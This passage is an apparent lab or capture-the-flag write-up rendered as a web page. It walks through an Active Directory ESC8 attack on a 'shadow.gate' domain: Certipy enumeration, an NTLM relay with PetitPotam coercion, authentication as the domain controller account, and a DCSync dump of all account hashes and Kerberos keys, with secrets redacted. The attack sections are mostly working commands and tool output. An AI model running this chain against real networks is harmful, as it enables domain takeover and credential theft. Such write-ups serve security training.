+[*] Retrieving CA configuration for 'shadow-DC01-CA' via RRP
+[!] Failed to connect to remote registry. Service should be starting now. Trying again...
+[*] Successfully retrieved CA configuration for 'shadow-DC01-CA'
+[*] Checking web enrollment for CA 'shadow-DC01-CA' @ 'DC01.shadow.gate'
+[!] Error checking web enrollment: timed out
+[!] Use -debug to print a stacktrace
+[*] Enumeration output:
+Certificate Authorities
+  0
+    CA Name                             : shadow-DC01-CA
+    DNS Name                            : DC01.shadow.gate
+    Certificate Subject                 : CN=shadow-DC01-CA, DC=shadow, DC=gate
+    Certificate Serial Number           : 749A4BA2BEA3CFBC41ECDFAEE502E46C
+    Certificate Validity Start          : 2026-01-12 02:50:31+00:00
+    Certificate Validity End            : 2046-01-12 03:00:31+00:00
+    Web Enrollment
+      HTTP
+        Enabled                         : True
+      HTTPS
+        Enabled                         : False
+    User Specified SAN                  : Disabled
+    Request Disposition                 : Issue
+    Enforce Encryption for Requests     : Enabled
+    Active Policy                       : CertificateAuthority_MicrosoftDefault.Policy
+    Permissions
+      Owner                             : SHADOW.GATE\Administrators
+      Access Rights
+        ManageCa                        : SHADOW.GATE\Administrators
+                                          SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        ManageCertificates              : SHADOW.GATE\Administrators
+                                          SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Enroll                          : SHADOW.GATE\Authenticated Users
+    [!] Vulnerabilities
+      ESC8                              : Web Enrollment is enabled over HTTP.
+Certificate Templates                   : [!] Could not find any certificate templates
+[manthan@manthanbhatt ShadowGate]$ 
+```
+- For ESC8 - It is a privesc vector where an attacker persorms an NTLM relay attack against ADCS HTTP-based enrollment endpoint
+## Coerce + relay
+```bash
+[manthan@manthanbhatt ShadowGate]$ certipy relay -target http://$target 
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Targeting http://10.1.122.165/certsrv/certfnsh.asp (ESC8)
+[-] Got error: [Errno 13] Permission denied
+[-] Use -debug to print a stacktrace
+[manthan@manthanbhatt ShadowGate]$ 
+```
+- Used same cmd with sudo
+![](img/04-relay-empty-username-redacted.png)
+- Trying again by adding subject line & template to Domain Controller, lets see what happens, hopes are low with current user's privileges.
+- Failed too
+- Let's try another tool petipotam, worked finally!!!!
+- Why it failed before: without `-subject` the relayed auth has an empty username, so certipy can't build the CSR (the error message suggests `-subject`). PetitPotam.py does the same coercion as nxc `coerce_plus` (MS-EFSR), just a different tool. The working run used `-subject`, the hostname `DC01.shadow.gate` as relay target, and PetitPotam.py.
+![](img/05-relay-dc01-cert-petitpotam.png)
+
+```bash
+# Terminal 1
+[manthan@manthanbhatt loot]$ sudo certipy relay -target http://DC01.shadow.gate -template DomainController -subject CN='shadow-DC01-CA' # without subject was failing (empty username)
+
+# Terminal 2
+python3 PetitPotam.py -u 'bbrown' -p '[REDACTED]' 10.200.146.116 $target
+```
+
+## Authenticate as DC01$
+- Now we can use this .pfx to authenticate using certipy & get the hash
+```bash
+[manthan@manthanbhatt loot]$ certipy auth -pfx dc01.pfx -dc-ip $target
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN DNS Host Name: 'DC01.shadow.gate'
+[*]     Security Extension SID: 'S-1-5-21-243493930-1113464705-3012771586-1000'
+[*] Using principal: 'dc01$@shadow.gate'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'dc01.ccache'
+[*] Wrote credential cache to 'dc01.ccache'
+[*] Trying to retrieve NT hash for 'dc01$'
+[*] Got hash for 'dc01$@shadow.gate': [REDACTED]:[REDACTED]
+[manthan@manthanbhatt loot]$ 
+```
+
+## DCSync
+- Final secret dump.
+```bash
+[manthan@manthanbhatt ShadowGate]$ secretsdump.py 'dc01$@DC01.shadow.gate' -hashes '[REDACTED]:[REDACTED]'
+Impacket v0.13.0 - Copyright Fortra, LLC and its affiliated companies 
+
+[-] RemoteOperations failed: DCERPC Runtime Error: code: 0x5 - rpc_s_access_denied 
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:[REDACTED]:[REDACTED]:::
+Guest:501:[REDACTED]:[REDACTED]:::
+krbtgt:502:[REDACTED]:[REDACTED]:::
+shadow.gate\ATHENA:1103:[REDACTED]:[REDACTED]:::
+shadow.gate\mbrownlee:1104:[REDACTED]:[REDACTED]:::
+shadow.gate\bbrown:1109:[REDACTED]:[REDACTED]:::
+shadow.gate\jtrueblood:1110:[REDACTED]:[REDACTED]:::
+shadow.gate\jsmith:1112:[REDACTED]:[REDACTED]:::
+shadow.gate\clocke:1113:[REDACTED]:[REDACTED]:::
+shadow.gate\tclarke:1114:[REDACTED]:[REDACTED]:::
+shadow.gate\jbradford:1115:[REDACTED]:[REDACTED]:::
+shadow.gate\amoss:1116:[REDACTED]:[REDACTED]:::
+DC01$:1000:[REDACTED]:[REDACTED]:::
+[*] Kerberos keys grabbed
+Administrator:aes256-cts-hmac-sha1-96:[REDACTED]
+Administrator:aes128-cts-hmac-sha1-96:[REDACTED]
+Administrator:des-cbc-md5:[REDACTED]
+krbtgt:aes256-cts-hmac-sha1-96:[REDACTED]
+krbtgt:aes128-cts-hmac-sha1-96:[REDACTED]
+krbtgt:des-cbc-md5:[REDACTED]
+shadow.gate\ATHENA:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\ATHENA:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\ATHENA:des-cbc-md5:[REDACTED]
+shadow.gate\mbrownlee:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\mbrownlee:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\mbrownlee:des-cbc-md5:[REDACTED]
+shadow.gate\bbrown:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\bbrown:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\bbrown:des-cbc-md5:[REDACTED]
+shadow.gate\jtrueblood:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\jtrueblood:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\jtrueblood:des-cbc-md5:[REDACTED]
+shadow.gate\jsmith:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\jsmith:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\jsmith:des-cbc-md5:[REDACTED]
+shadow.gate\clocke:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\clocke:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\clocke:des-cbc-md5:[REDACTED]
+shadow.gate\tclarke:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\tclarke:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\tclarke:des-cbc-md5:[REDACTED]
+shadow.gate\jbradford:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\jbradford:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\jbradford:des-cbc-md5:[REDACTED]
+shadow.gate\amoss:aes256-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\amoss:aes128-cts-hmac-sha1-96:[REDACTED]
+shadow.gate\amoss:des-cbc-md5:[REDACTED]
+DC01$:aes256-cts-hmac-sha1-96:[REDACTED]
+DC01$:aes128-cts-hmac-sha1-96:[REDACTED]
+DC01$:des-cbc-md5:[REDACTED]
+[*] Cleaning up... 
+[manthan@manthanbhatt ShadowGate]$ 
+```
+
+
+
+# Lessons
+- See the report: [the case file](./)
+</script>
+<script src="https://cdn.jsdelivr.net/npm/marked@12.0.2/marked.min.js"></script>
+<script>document.getElementById("out").innerHTML=marked.parse(document.getElementById("md").textContent);</script>
+</body></html>
